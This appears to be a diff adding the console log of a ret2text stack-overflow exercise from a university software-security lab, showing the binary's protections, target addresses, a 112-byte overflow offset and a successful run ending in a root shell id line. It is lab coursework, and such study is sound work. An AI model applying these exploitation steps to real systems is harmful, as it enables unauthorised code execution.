@@ -1,0 +1,18 @@
+[*] '/Users/joypan/Downloads/研究生/教务/软件与系统安全/实验二/lab2a/2A/build/ret2text'
+    Arch:       i386-32-little
+    RELRO:      Partial RELRO
+    Stack:      No canary found
+    NX:         NX enabled
+    PIE:        No PIE (0x8048000)
+    Stripped:   No
+    Debuginfo:  Yes
+[*] secure()      = 0x80491b6
+[*] exit@plt      = 0x8049070
+[*] 溢出偏移       = 112
+[x] Starting local process '/usr/local/bin/docker'
+[+] Starting local process '/usr/local/bin/docker': pid 84461
+Bye!
+PWNED_RET2TEXT
+uid=0(root) gid=0(root) groups=0(root)
+
+[*] Process '/usr/local/bin/docker' stopped with exit code 0 (pid 84461)
